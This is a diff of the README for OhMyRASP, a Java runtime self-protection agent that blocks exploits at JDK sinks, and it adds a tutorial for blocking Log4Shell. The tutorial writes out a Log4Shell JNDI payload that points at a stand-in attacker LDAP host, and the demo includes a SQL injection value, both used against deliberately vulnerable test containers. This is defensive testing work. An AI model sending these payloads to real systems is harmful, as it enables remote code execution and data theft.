@@ -1,6 +1,21 @@
 # OhMyRASP
 
-Self-hosted Java RASP built on bytecode instrumentation, call-stack analysis, and request-context correlation. Runs inside the JVM across JDK 8–25 LTS releases (with intermediate JDK 11+ releases supported by default), either paired with a Rust host daemon and Go/React control plane, or standalone as signed [shirudo](https://github.com/shirudo-dev/shirudo) Java upatches.
+OhMyRASP is a Java agent that stops an exploit at the method that the exploit has to call. That method is the sink. `ProcessBuilder.start`, `InitialContext.lookup`, `Statement.execute`, and `ObjectInputStream.resolveClass` are sinks.
+
+A filter in front of the application sees the request bytes. It cannot see what the application does with them. The agent runs inside the JVM, so it reads the argument that the application passes to the sink. It judges the call on these kinds of evidence.
+
+- **Taint inference.** Request input appears in the argument, so the agent infers that the attacker controls part of the argument. A short input such as `id` or `or` matches only as a whole word, so it does not match inside `grid` or `order`. The match also covers the URL-decoded, Unicode-unescaped, HTML-entity-decoded, and Base64-decoded forms of the input. Except for MyBatis mapper SQL, the agent does not follow data through the application.
+- **Syntactic confinement.** Input that the application copies into SQL text is safe only inside one literal. The agent flags a statement when request input supplies SQL structure outside a quoted literal.
+- **Call stack.** The frames above the sink show how the call got there. The agent treats a process start under the frames of an OGNL or SpEL expression engine as an exploit. The builds for Java 8, 11, and 17 do the same under a deserializer frame.
+- **The argument alone.** Some arguments are exploits without a request. Examples are a class on the agent's deserialization list, a remote JNDI name such as `ldap://host/name`, and a reverse-shell command. In `block` mode the agent blocks these calls outside an HTTP request too.
+
+A blocking rule stops the call when the agent runs in `block` mode. A rule that only logs records the finding and lets the call run. `monitor` mode does the same for every rule.
+
+The repository replays real exploits to test the rules. Each script under [`java-agent/acceptance/vulhub/`](java-agent/acceptance/vulhub/) runs an exploit against two [Vulhub](https://github.com/vulhub/vulhub) containers. One container has no agent, and the exploit must work there. In the other container the agent must block the exploit. The setup-boundary scripts for Confluence and Jira are the exceptions. [`docs/development/vulhub-coverage.md`](docs/development/vulhub-coverage.md) lists every Java target in the audited Vulhub snapshot with its evidence. For false positives, [`java-agent/scripts/FpReport.java`](java-agent/scripts/FpReport.java) feeds benign inputs to the detectors. The `benign-app-replay` probe sends ordinary traffic through a servlet application with the agent in `block` mode.
+
+One file, `ohmyrasp-agent-all.jar`, holds a separate build of the agent for each of JDK 8, 11, 17, and 21 or later. The JAR starts the build that fits the JVM. The agent contains no script engine. It opens no connection to another host. By default it appends events to `/tmp/ohmyrasp-events.jsonl`. `ohmyrasp-daemon`, a Rust process on the same host, reads that file. The daemon sets the mode to `off`, `monitor`, or `block` without a JVM restart. The control plane is a Go API and a web console that you host yourself. When you connect the daemon to the control plane, the daemon uploads the detections and pulls policy. Use the control plane to roll out policy. The web console shows the detections from every connected JVM.
+
+Read [the trade-offs and limits](#when-to-use-ohmyrasp) before you deploy the agent.
 
 [![CI](https://github.com/xuing/oh-my-rasp/actions/workflows/control.yml/badge.svg)](https://github.com/xuing/oh-my-rasp/actions/workflows/control.yml)
 [![Release](https://img.shields.io/github/v/release/xuing/oh-my-rasp?include_prereleases)](https://github.com/xuing/oh-my-rasp/releases)
@@ -10,9 +25,79 @@ Self-hosted Java RASP built on bytecode instrumentation, call-stack analysis, an
 
 **Languages:** English | [简体中文](README.zh-CN.md)
 
-## Try the local demo
+![The Threats page of the OhMyRASP web console](docs/images/console-threats.png)
 
-Start Tomcat 11 with the agent in `block` mode and the Rust daemon's local console (first source build typically takes 1–2 minutes depending on network and CPU):
+The web console lists the attacks that the agent detected in the demo application.
+
+## See the agent block an attack
+
+### Block Log4Shell without a build
+
+This section attaches the released agent JAR to a Solr container that has a vulnerable Log4j. The vulnerability is Log4Shell, CVE-2021-44228. You send a Log4Shell request. Then you read the block event in the container log. You need Docker, `curl`, and a POSIX shell.
+
+1. Download the agent JAR from the latest release.
+
+```bash
+curl -fsSLO https://github.com/xuing/oh-my-rasp/releases/latest/download/ohmyrasp-agent-all.jar
+```
+
+The file `ohmyrasp-agent-all.jar` is now in the current directory.
+
+2. Start Solr from the [Vulhub](https://github.com/vulhub/vulhub) image with the agent attached.
+
+```bash
+docker run -d --name ohmyrasp-solr -p 8983:8983 \
+	-v "$PWD/ohmyrasp-agent-all.jar:/opt/ohmyrasp/ohmyrasp-agent-all.jar:ro" \
+	-e SOLR_OPTS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-all.jar -Dohmyrasp.standalone=true" \
+	vulhub/solr:8.11.0
+```
+
+Docker prints the container ID. `-Dohmyrasp.standalone=true` selects [standalone mode](docs/agent.md#operating-modes), which blocks and writes events to `stderr`.
+
+3. Wait until Solr answers.
+
+```bash
+until curl -sf -o /dev/null "http://localhost:8983/solr/admin/info/system"; do sleep 2; done
+```
+
+The command prints nothing. It returns when Solr is ready, after about half a minute.
+
+4. Send the Log4Shell request. The request tells Log4j to look up a name on an LDAP server that the attacker chooses.
+
+```bash
+curl -s -o /dev/null -w '%{http_code}\n' -G "http://localhost:8983/solr/admin/cores" \
+	--data-urlencode 'action=${jndi:ldap://attacker.example:1389/Exploit}'
+```
+
+`curl` prints `400`. Solr rejects the unknown action with or without the agent, so the status does not show the block.
+
+5. Read the block events in the container log.
+
+```bash
+docker logs ohmyrasp-solr 2>&1 | grep ohmyrasp-detection
+```
+
+You see more than one line like this line, because Log4j resolves the name more than once for one request.
+
+```json
+{"event":"ohmyrasp-detection","timestamp":1796465024417,"hook":"InitialContext.lookup","algorithm":"java8_jndi_remote_lookup","action":"block","confidence":92,"message":"Remote JNDI lookup reached a Java 8 naming sink","details":{"lookup":"ldap://attacker.example:1389/Exploit","decision_basis":"url_scheme_selection"}}
+```
+
+6. Remove the container.
+
+```bash
+docker rm -f ohmyrasp-solr
+```
+
+Docker prints `ohmyrasp-solr`.
+
+To see Log4j connect out from a container that has no agent, run [`java-agent/acceptance/vulhub/log4j/solr-java8.sh`](java-agent/acceptance/vulhub/log4j/solr-java8.sh). The script sends the request to that container and records the connection on a listener.
+
+### Run the demo with the daemon console
+
+You start two containers. One container runs a Tomcat 11 application that is vulnerable on purpose. The demo attaches the agent to the application, and the agent starts in `block` mode on a fresh volume. The other container runs `ohmyrasp-daemon`. You attack the application. Then you open the daemon console. Docker builds the agent, the application, and the daemon from source. The first build takes a few minutes.
+
+Run these commands from a clone of this repository.
 
 ```bash
 cd java-agent
@@ -26,7 +111,9 @@ curl -i -G --data-urlencode "value=' OR '1'='1" "http://localhost:18090/rasp/sql
 curl -s "http://localhost:7070/api/events?limit=5"
 ```
 
-Open `http://localhost:7070` in a browser for the daemon's live attack events, hook latency, and runtime mode switching (`off` / `monitor` / `block`).
+Open `http://localhost:7070` in a browser. The daemon console shows the attack log, a switch for the mode, and switches for the detection algorithms that fired most often. The **Business latency impact** panel shows percentiles of the time that single hook calls took. The samples come from live traffic, including the demo's health check.
+
+![The daemon console after a run of attacks and benign requests](docs/images/daemon-console.png)
 
 > The demo app uses port `18090`, which is also the control-plane API port. Set `OHMYRASP_DEMO_PORT` if you run both together.
 
@@ -40,7 +127,7 @@ OhMyRASP fits self-hosted Java services on JDK 8–25 LTS (and intermediate JDK 
 
 **Trade-offs and limits:**
 
-- **Signature-based detection, not bytecode taint tracking:** Sinks correlate arguments against `ThreadLocal<RequestContext>` request parameters via substring matching and inspect live call stacks. Arbitrary multi-hop string transformations or async executor boundaries without HTTP context are outside taint correlation unless covered by a stack or sink rule.
+- **Taint inference, not taint tracking:** Sinks correlate arguments against `ThreadLocal<RequestContext>` request parameters via substring matching and inspect live call stacks. Arbitrary multi-hop string transformations or async executor boundaries without HTTP context are outside taint correlation unless covered by a stack or sink rule.
 - **JVM-process trust boundary:** A `-javaagent` runs inside the JVM it protects. `root` or the JVM-launching user can omit `-javaagent` or override environment variables unless you deploy signed shirudo JARs (`lock_config=true`) alongside kernel enforcement (such as shirudo BPF upatches).
 - **Pre-release status:** OhMyRASP is experimental pre-1.0 software. APIs, policy schemas, and packaging formats may change before `1.0`.
 
@@ -79,43 +166,6 @@ OhMyRASP intercepts execution inside JDK sinks rather than matching regexes on H
 - **Non-blocking hot path:** Findings queue asynchronously to a local NDJSON spool (`stderr` in shirudo standalone mode). Runtime mode switches (`off` / `monitor` / `block`) apply without restarting the JVM.
 
 Full specification: [docs/detection.md](docs/detection.md).
-
-## Shirudo Java Upatch Packages
-
-OhMyRASP ships ready-to-sign **[shirudo](https://github.com/shirudo-dev/shirudo) Java upatch packages** in [`deploy/shirudo/`](deploy/shirudo/README.md) for targets managed by shirudo's pull-based, ML-DSA-87 signed, TPM2-measured deployment model.
-
-Install one package, **`ohmyrasp`**. It holds every agent line, and each JVM on the host, from Java 8 to Java 25, starts the line that fits its Java version. A JVM that fits no line writes one JSON line to `stderr` and starts without protection; the launcher never stops a JVM. A second OhMyRASP package on the same host is harmless: one line starts per JVM.
-
-| Package | Starts on | Upatch JAR | Gradle module |
-|---|---|---|---|
-| **`ohmyrasp`** (default) | Java 8 to 25, the line that fits | `ohmyrasp.jar` | `:agents:all` |
-| `ohmyrasp-java8` | Java 8 only | `ohmyrasp-java8.jar` | `:agents:java8` |
-| `ohmyrasp-java11` | Java 11 and later | `ohmyrasp-java11.jar` | `:agents:java11` |
-| `ohmyrasp-java17` | Java 17 and later | `ohmyrasp-java17.jar` | `:agents:java17` |
-| `ohmyrasp-java21` | Java 21 and later (including Java 25) | `ohmyrasp-java21.jar` | `:agents:java21` |
-
-The per-line packages are for hosts pinned to one Java version. The universal package also lists the advisories whose tested exploit path the agent blocks in its Beefile (`fixes`, read by shirudo's backend); the list is in [deploy/shirudo/ohmyrasp/README.md](deploy/shirudo/ohmyrasp/README.md).
-
-Each shirudo JAR embeds `META-INF/ohmyrasp-shirudo.properties` (`standalone=true`, `lock_config=true`, `mode=block`, `control=none`, `log=stderr`, `latency_sample=0`):
-
-- Starts **zero background threads** (no control-file poller, no spool writer).
-- Ignores `/tmp/ohmyrasp-control.json` and hostile `OHMYRASP_MODE` / `OHMYRASP_CONTROL` overrides (`lock_config=true` is read strictly from the signed JAR).
-- Emits structured JSON detections directly to `stderr` without creating `/tmp/ohmyrasp-events.jsonl` or `hook_latency` noise.
-- Blocks findings outside an HTTP request as inside one, except a cloud provider's own credential client reading instance metadata and a few request-defined rules of the primary line ([Outside an HTTP request](docs/detection.md#outside-an-http-request)). The universal `ohmyrasp.jar` also bakes `outside_request` (`block`, or `log` when built with `--outside-request log`).
-
-Build and sign all `.bee` packages from source, or grab `ohmyrasp-shirudo-upatches-<version>.tar.gz` from [GitHub Releases](https://github.com/xuing/oh-my-rasp/releases):
-
-```sh
-# Build & sign all .bee packages with your operator ML-DSA-87 keys
-./deploy/shirudo/build-all.sh "<version>" --keys-dir "<keys>"
-
-# Or build JARs only and run Beefile/JAR checks + Temurin 8/11/17/21/25 smoke tests
-./deploy/shirudo/build-all.sh --jar-only
-./deploy/shirudo/verify-shirudo-upatch.sh
-./deploy/shirudo/smoke-test.sh
-```
-
-See [deploy/shirudo/README.md](deploy/shirudo/README.md) for `shirudo bpm install`, Java 8 `JAVA_TOOL_OPTIONS` limits, container bind-mounts, and security boundaries.
 
 ## Quick Start
 
@@ -171,7 +221,7 @@ docker compose --env-file .env -f docker-compose.yml up -d --build
 | Grafana / Prometheus / Alertmanager | `:13000` / `:19090` / `:19093` |
 | ClickHouse HTTP | `http://<host>:18123` |
 
-Sign in as `admin@ohmyrasp.local` with `OHMYRASP_BOOTSTRAP_ADMIN_PASSWORD`, create an application to obtain `app_id`, `app_secret`, and `environment_id`, then start the [host daemon](daemon/README.md) alongside your JVM (both default to `/tmp/ohmyrasp-events.jsonl` and `/tmp/ohmyrasp-control.json`):
+Sign in as `admin@ohmyrasp.local` with `OHMYRASP_BOOTSTRAP_ADMIN_PASSWORD`, create an application and an environment for it to obtain `app_id`, `app_secret`, and `environment_id`, then start the [host daemon](daemon/README.md) alongside your JVM (both default to `/tmp/ohmyrasp-events.jsonl` and `/tmp/ohmyrasp-control.json`):
 
 ```bash
 # 1. Start the host daemon (handles registration, policy sync, offline buffering, and event upload)
@@ -188,36 +238,17 @@ java -javaagent:/opt/ohmyrasp/ohmyrasp-agent-all.jar \
 
 Full walkthrough: [docs/getting-started.md](docs/getting-started.md).
 
-### Optional semantic decision model (e.g. Jev)
+### Optional semantic decision model
 
-Every semantic hook family (`command`, `deserialization`, `expression`, `fileupload`, `jndi`, `readfile`, `request`, `sql`, `ssrf`, `writefile`, `xxe`) supports an optional, **default-OFF** semantic decision model detector (`*_semantic_decision`). Binary bounds checks such as `base64` are excluded. When disabled (the default), hooks take a single volatile-read fast path with zero allocations or network calls.
+The semantic decision model is an optional detector. It is off by default. When you turn it on, the agent can send a case to an external model provider and act on the verdict. A case is an input that no built-in rule matched, or a finding of a built-in rule. By default, the agent sends an unmatched input only when a local pre-filter finds the input suspicious. `ohmyrasp-daemon` sends the request, so the JVM never connects to the model provider and never holds the provider's API key. While the detector is off, its cost at each sink is one read of a volatile field. [docs/decision-model.md](docs/decision-model.md) describes how the detector works and how to configure it.
 
-To isolate external network traffic, TLS, provider compatibility, and upstream API keys from the protected JVM, the **Rust host daemon** acts as the semantic decision broker:
+## Shirudo Java upatch packages
 
-- The daemon talks to the configured upstream provider (`jev` via TypeSafe AI System One `https://api.typesafe.ai/v1/systemone` by default, `openai_decisions` via OpenAI Decisions API `https://api.openai.com/v1/decisions` with `gpt-6-luna`, `generic_http`, or `openai_compatible`), keeps `OHMYRASP_DECISION_MODEL_API_KEY` strictly host-daemon-local (never stored in cloud policies, written to `control.json`, or forwarded across provider/origin changes), separates host baseline from cloud overlay ownership, disables upstream HTTP redirects, enforces public `https://` resolution on cloud-configured endpoints, enforces URI exclude/allowlists before upstream submission, bounds in-flight evaluations, and maintains a shared TTL cache, circuit breaker, and Prometheus metrics.
-- Local broker transport (`unix_socket` and/or loopback `endpoint`) and the rotated 32-byte broker authentication secret live exclusively in a restricted `decision-broker.json` bootstrap file (`0600`/`0640`, never written to `control.json` or `control.json.bak`); `control.json` carries only non-secret policy. On Unix domain sockets the daemon also verifies kernel `SO_PEERCRED` peer identity.
-- The Java agent (primary and backport lines) guards disabled hooks with a single volatile read before touching `currentRequest()`, thread-locals, or servlet getters, verifies ancestor/owner/mode trust without following symlinks (rejecting an untrusted `control.json` whole and hot-reloading rotated `decision-broker.json` across daemon restarts), and uses non-blocking `SocketChannel` I/O (bypassing JVM HTTP/SOCKS proxies and DNS, bounded end-to-end by `timeout_ms`) to complete an authenticated two-step handshake (`POST /api/decision/challenge` -> `POST /api/decision/evaluate` or `POST /api/decision/observe`, single-use replay rejection, per-exchange `hmac-ctr-v2` Encrypt-then-MAC confidentiality) before sending redacted, body-projected, bounded context.
-- Within an active HTTP servlet dispatch, the agent lazily attaches a bounded structural breadcrumb ring of prior eligible sink activity (`request_chain`, cleared automatically on dispatch exit and isolated across nested dispatches) with a per-request sink-diversity evaluation budget (retaining prior semantic blocks for retries and honoring `fail_mode=closed` on budget exhaustion) so multi-stage chains (e.g. `fileupload -> readfile -> command`) preserve prior context without amplifying noisy loops. When a hook cannot block (such as `monitor` mode, policy-configured `log` rules, or non-blocking scopes), the agent routes to non-blocking `POST /api/decision/observe` (`202 Accepted` after verified `observation_id`, short local admission cap `<= 150ms` covering preparation and handshake, zero extra JVM threads), moving remote model latency off the business thread while the daemon scores in a bounded volatile worker pool (under a dedicated observe permit cap so synchronous blocking always keeps reserved capacity and an isolated circuit breaker) and persists findings (`action="log"`) through its durable WAL outbox.
-- Triggering is gated by a per-entry-point hook whitelist (`enabled_hooks`; empty disables all hooks), optional URI allowlist/excludelist, a fast local suspicious pre-filter (`require_suspicious=true` by default), and `trigger_mode` (`suspicious_miss`, `adjudicate_findings`, or `both`).
-- Calibrated probability gates default to **`block_threshold = 0.85`** (block in block mode when `p >= 0.85`) and **`log_threshold = 0.50`** (emit an advisory `log` event with `decision_probability` when `0.50 <= p < 0.85`; allow silently below `0.50`), with `timeout_ms = 1500` and `fail_mode = open` (`closed` is optional).
+[shirudo](https://github.com/shirudo-dev/shirudo) is an eBPF-based security platform with a pull-based, signed deployment model. A Java upatch is a signed shirudo package that carries a JAR. A JVM loads that JAR as a Java agent. OhMyRASP ships as Java upatch packages in [`deploy/shirudo/`](deploy/shirudo/README.md).
 
-| Configuration surface | How to configure |
-|---|---|
-| Web console | **Protection Config -> Semantic Decision Model** (`protection.decision_model` per application/environment with scoped reset to inherit/host defaults; public `https://` endpoints without credentials/query/fragment only; upstream API keys remain host-daemon-local) |
-| Host daemon env / TOML / CLI | `OHMYRASP_DECISION_MODEL_ENABLED=true`, `OHMYRASP_DECISION_MODEL_PROVIDER=jev` (or `openai_decisions`, `generic_http`, `openai_compatible`), `OHMYRASP_DECISION_MODEL_API_KEY=<key>`, `OHMYRASP_DECISION_MODEL_MODEL=jev-latest` (or `gpt-6-luna`), `OHMYRASP_DECISION_MODEL_UNIX_SOCKET=/run/ohmyrasp/decision-broker.sock`, `OHMYRASP_DECISION_MODEL_BOOTSTRAP_PATH=/run/ohmyrasp/decision-broker.json`, `OHMYRASP_DECISION_MODEL_BLOCK_THRESHOLD=0.85`, `OHMYRASP_DECISION_MODEL_LOG_THRESHOLD=0.50`, `OHMYRASP_DECISION_MODEL_HOOKS=sql,command,request`, `OHMYRASP_DECISION_MODEL_URI_ALLOWLIST=/api/*`, `OHMYRASP_DECISION_MODEL_URI_EXCLUDELIST=/healthz` (or `[decision_model]` in `ohmyrasp-daemon.toml`, or `POST /api/decision/config` on the daemon console) |
-| Standalone Java agent (custom local broker / pinned bootstrap) | `OHMYRASP_DECISION_MODEL_ENABLED=true`, `OHMYRASP_DECISION_BROKER_BOOTSTRAP=/run/ohmyrasp/decision-broker.json` (or `OHMYRASP_DECISION_BROKER_UNIX_SOCKET` / `OHMYRASP_DECISION_BROKER_ENDPOINT=http://127.0.0.1:19801/api/decision/evaluate` + `OHMYRASP_DECISION_BROKER_TOKEN=<token>`, plus optional `OHMYRASP_DECISION_BROKER_UID=<uid>`; matching `-Dohmyrasp.decision_broker.*` / `-Dohmyrasp.decision_model.*` JVM properties; locked Shirudo JARs ignore external overrides unless baked) |
+Install the `ohmyrasp` package. A JVM on Java 8, or on Java 11 or later, that loads the package JAR starts the agent build that fits its Java version. On another Java version the JVM starts without protection. That JVM writes one JSON line to `stderr` that gives the reason. The package JARs do not need `ohmyrasp-daemon`. The signed JAR carries the mode, and the default mode is `block`. `OHMYRASP_MODE` and a control file cannot change the mode. By default the JAR starts no control-file poller and no log-file writer thread. Detections go to the JVM's `stderr` as JSON lines unless a log override names a file.
 
-```bash
-# Enable TypeSafe AI Jev on the host daemon (Java agent picks it up automatically via control.json)
-OHMYRASP_DECISION_MODEL_ENABLED=true \
-OHMYRASP_DECISION_MODEL_PROVIDER=jev \
-OHMYRASP_DECISION_MODEL_MODEL=jev-latest \
-OHMYRASP_DECISION_MODEL_API_KEY=<typesafe-api-key> \
-OHMYRASP_DECISION_MODEL_BLOCK_THRESHOLD=0.85 \
-OHMYRASP_DECISION_MODEL_LOG_THRESHOLD=0.50 \
-OHMYRASP_DECISION_MODEL_HOOKS=sql,command,expression,jndi,ssrf \
-ohmyrasp-daemon --default-mode block
-```
+Download the pre-built JARs and the package bundle from [GitHub Releases](https://github.com/xuing/oh-my-rasp/releases). [deploy/shirudo/README.md](deploy/shirudo/README.md) says which JVMs load the package. It also covers the per-version packages, signing, verification, the advisories that the `ohmyrasp` package lists, and the limits.
 
 ## Architecture
 
